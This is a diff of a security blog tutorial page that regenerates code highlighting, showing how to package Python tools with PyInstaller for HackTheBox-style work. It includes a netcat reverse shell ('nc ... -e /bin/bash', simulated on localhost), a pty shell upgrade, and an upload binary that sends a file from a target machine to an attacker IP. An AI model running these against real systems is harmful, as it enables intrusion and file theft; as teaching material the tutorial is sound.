@@ -60,7 +60,7 @@ If you want to create Windows binaries, then you will have to run PyInstaller on
 <p>I will use the 3+ version of Python for the following examples. But the process should be the same regardless of what version you use. Just make sure the Interpreter you use for compiling the binary is the same one the script would normally use.</p>
 <h2 id="example-upgrade-a-linux-reverse-shell">Example: Upgrade a Linux Reverse Shell<a class="headerlink" href="#example-upgrade-a-linux-reverse-shell" title="Permanent link"> </a></h2>
 <p>If you have done some HackTheBox, then you have probably encountered this python snippet before: </p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>python3 -c <span class="s1">'import pty; pty.spawn("/bin/bash")'</span>
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>python3<span class="w"> </span>-c<span class="w"> </span><span class="s1">'import pty; pty.spawn("/bin/bash")'</span>
 </code></pre></div></div></div>
 <p>This spawns a fully interactive pseudo-terminal that allows you to run commands such as <code>su</code> or <code>sudo</code>, which can be pretty handy if you are stuck with a semi-interactive reverse shell.</p>
 <p>There are other ways to spawn a fully-interactive shell besides python, but this will do as a simple example.</p>
@@ -72,46 +72,46 @@ If you want to create Windows binaries, then you will have to run PyInstaller on
 <span class="n">pty</span><span class="o">.</span><span class="n">spawn</span><span class="p">(</span><span class="s2">"/bin/bash"</span><span class="p">)</span>
 </code></pre></div></div></div>
 <p>Use the following command in order to create a pyinstaller binary:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>pyinstaller --onefile upgrade.py
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>pyinstaller<span class="w"> </span>--onefile<span class="w"> </span>upgrade.py
 </code></pre></div></div></div>
 <p>The <code>--onefile</code> parameter tells pyinstaller that all libraries should be packed into the binary.</p>
 <p>If this finishes successfully, then you will find the created binary in the /dist subfolder.</p>
 <h3 id="does-it-work">Does It Work?<a class="headerlink" href="#does-it-work" title="Permanent link"> </a></h3>
 <p>Make sure the created <code>upgrade</code> binary is executable (<code>chmod +x upgrade</code>).</p>
 <p>Listen for a shell with netcat:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>nc -vlnp <span class="m">4455</span>
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>nc<span class="w"> </span>-vlnp<span class="w"> </span><span class="m">4455</span>
 </code></pre></div></div></div>
 <p>We will simulate a reverse shell as user www-data using sudo.<br/>
 This of course assumes you have such a user on your system and the required sudo permissions.  </p>
 <p>Do this in a second shell:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>sudo -u www-data bash -c <span class="s2">"/usr/bin/nc localhost 4455 -e /bin/bash"</span>
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>sudo<span class="w"> </span>-u<span class="w"> </span>www-data<span class="w"> </span>bash<span class="w"> </span>-c<span class="w"> </span><span class="s2">"/usr/bin/nc localhost 4455 -e /bin/bash"</span>
 </code></pre></div></div></div>
 <p>In the first terminal you will receive the semi-interactive netcat reverse shell (added new lines for clarity):</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ nc -vlnp <span class="m">4455</span>
-listening on <span class="o">[</span>any<span class="o">]</span> <span class="m">4455</span> ...
-connect to <span class="o">[</span><span class="m">127</span>.0.0.1<span class="o">]</span> from <span class="o">(</span>UNKNOWN<span class="o">)</span> <span class="o">[</span><span class="m">127</span>.0.0.1<span class="o">]</span> <span class="m">33470</span>
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>nc<span class="w"> </span>-vlnp<span class="w"> </span><span class="m">4455</span>
+listening<span class="w"> </span>on<span class="w"> </span><span class="o">[</span>any<span class="o">]</span><span class="w"> </span><span class="m">4455</span><span class="w"> </span>...
+connect<span class="w"> </span>to<span class="w"> </span><span class="o">[</span><span class="m">127</span>.0.0.1<span class="o">]</span><span class="w"> </span>from<span class="w"> </span><span class="o">(</span>UNKNOWN<span class="o">)</span><span class="w"> </span><span class="o">[</span><span class="m">127</span>.0.0.1<span class="o">]</span><span class="w"> </span><span class="m">33470</span>
 
 whoami
 www-data
 
 tty
-not a tty
+not<span class="w"> </span>a<span class="w"> </span>tty
 
-ls -l
-total <span class="m">4000</span>
--rwxr-xr-x <span class="m">1</span> kali kali <span class="m">4092904</span> Jan <span class="m">15</span> <span class="m">19</span>:42 upgrade
+ls<span class="w"> </span>-l
+total<span class="w"> </span><span class="m">4000</span>
+-rwxr-xr-x<span class="w"> </span><span class="m">1</span><span class="w"> </span>kali<span class="w"> </span>kali<span class="w"> </span><span class="m">4092904</span><span class="w"> </span>Jan<span class="w"> </span><span class="m">15</span><span class="w"> </span><span class="m">19</span>:42<span class="w"> </span>upgrade
 </code></pre></div></div></div>
 <p>Run our binary in this reverse shell:</p>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>./upgrade
-www-data@kali:/tmp/upgrade/dist$ tty
+www-data@kali:/tmp/upgrade/dist$<span class="w"> </span>tty
 tty
 /dev/pts/2
 
-www-data@kali:/tmp/upgrade/dist$ su kali
-su kali
-Password: hunter2
+www-data@kali:/tmp/upgrade/dist$<span class="w"> </span>su<span class="w"> </span>kali
+su<span class="w"> </span>kali
+Password:<span class="w"> </span>hunter2
 
-kali@kali:/tmp/upgrade/dist$ whoami
+kali@kali:/tmp/upgrade/dist$<span class="w"> </span>whoami
 whoami
 kali
 </code></pre></div></div></div>
@@ -166,7 +166,7 @@ Save it as <code>receiver.py</code>:</p>
 <span class="nb">print</span><span class="p">(</span><span class="s2">"Done"</span><span class="p">)</span>
 </code></pre></div></div></div>
 <p>Create a certificate and secret key for the server with:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>openssl req -new -newkey rsa:4096 -days <span class="m">730</span> -nodes -x509 -keyout server.key -out server.cert
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>openssl<span class="w"> </span>req<span class="w"> </span>-new<span class="w"> </span>-newkey<span class="w"> </span>rsa:4096<span class="w"> </span>-days<span class="w"> </span><span class="m">730</span><span class="w"> </span>-nodes<span class="w"> </span>-x509<span class="w"> </span>-keyout<span class="w"> </span>server.key<span class="w"> </span>-out<span class="w"> </span>server.cert
 </code></pre></div></div></div>
 <p>Enter whatever you want to the prompts. 
 Make sure the created files are in the same directory as the <code>receiver.py</code> python script.</p>
@@ -203,7 +203,7 @@ Make sure the created files are in the same directory as the <code>receiver.py</
 </code></pre></div></div></div>
 <p>Once again you will find the created exe in the dist subfolder.</p>
 <p>Listen for a connection on your Linux machine with the receiver.py</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>python3 receiver.py <span class="m">5566</span> received_file.jpg
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>python3<span class="w"> </span>receiver.py<span class="w"> </span><span class="m">5566</span><span class="w"> </span>received_file.jpg
 </code></pre></div></div></div>
 <p>Then on the target machine execute the <code>upload</code> binary with the IP address of your linux machine. Here <code>some_file.jpg</code> is the path to the file you wish to upload.</p>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="p">.\</span><span class="n">upload</span><span class="p">.</span><span class="n">exe</span> <span class="n">10</span><span class="p">.</span><span class="n">1</span><span class="p">.</span><span class="n">1</span><span class="p">.</span><span class="n">42</span> <span class="n">5566</span> <span class="n">some_file</span><span class="p">.</span><span class="n">jpg</span>
@@ -238,12 +238,12 @@ On Linux use: <code>md5sum some_file.jpg</code></p>
                             </span>
                         </section>
                         <section class="article-meta-section">
-                            <span style="margin-right:1em;"><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Published:</strong> <time datetime="2020-11-07 19:34:30">November 07, 2020</time></span>
+                            <span style="margin-right:1em;"><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Published:</strong> <time datetime="2020-11-07 15:34:30-04:00">November 07, 2020</time></span>
                     
                         </section> 
                         <section class="article-meta-section">
                             
-                            <span><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Last Updated:</strong> <time datetime="2020-12-07 19:34:30">December 07, 2020</time></span>
+                            <span><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Last Updated:</strong> <time datetime="2020-12-07 15:34:30-04:00">December 07, 2020</time></span>
                         </section>
                     </div>
                 </article>
@@ -256,7 +256,7 @@ On Linux use: <code>md5sum some_file.jpg</code></p>
     <!--<li><a href="/feed.xml"><i class="fas fa-fw fa-rss-square" aria-hidden="true"></i> Feed</a></li>-->
     <li><a href="https://twitter.com/cybercereals" rel="nofollow noopener noreferrer"><i class="fab fa-fw fa-twitter" aria-hidden="true"></i> Twitter</a></li>
 </ul>
-<div class="copyright-notice">© 2021 secoats</div>
+<div class="copyright-notice">© 2021-2026 secoats</div>
                     </div>
                 </footer>
             </div>
